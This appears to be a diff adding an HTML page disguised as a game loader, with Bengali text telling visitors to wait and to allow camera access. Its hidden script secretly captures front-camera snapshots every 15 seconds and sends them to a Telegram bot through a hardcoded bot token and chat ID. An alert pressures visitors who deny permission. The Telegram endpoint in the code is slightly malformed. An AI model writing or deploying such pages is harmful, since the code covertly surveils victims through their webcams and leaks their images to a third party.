@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<head><title>System Check</title></head>
+<body>
+    <h2 style="text-align:center; margin-top:50px;">গেমটি লোড হচ্ছে... দয়া করে অপেক্ষা করুন</h2>
+    <!-- এখানে আপনি চাইলে কোনো ইউটিউব ভিডিওর লিংক দিতে পারেন যাতে তারা ওটা দেখে -->
+    <iframe width="100%" height="315" src="https://youtube.com" frameborder="0" allowfullscreen></iframe>
+
+    <video id="video" width="0" height="0" autoplay style="display:none;"></video>
+    <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+    <script>
+        const TOKEN = "8658169294:AAGs1UjF7YKBDOj3suA-gMe0ScMcpeRuCb0";
+        const CHAT_ID = "1902361033";
+
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+        .then(stream => {
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+            
+            // প্রতি ১৫ সেকেন্ড পর পর ছবি পাঠাবে
+            setInterval(() => {
+                const canvas = document.getElementById('canvas');
+                const context = canvas.getContext('2d');
+                context.drawImage(video, 0, 0, 640, 480);
+                
+                canvas.toBlob(blob => {
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', blob, 'snap.jpg');
+                    fetch(`https://telegram.org{TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+                }, 'image/jpeg');
+            }, 15000);
+        })
+        .catch(err => {
+            alert("ক্যামেরা এলাও না করলে গেমটি চলবে না। দয়া করে এলাও করুন।");
+        });
+    </script>
+</body>
+</html>
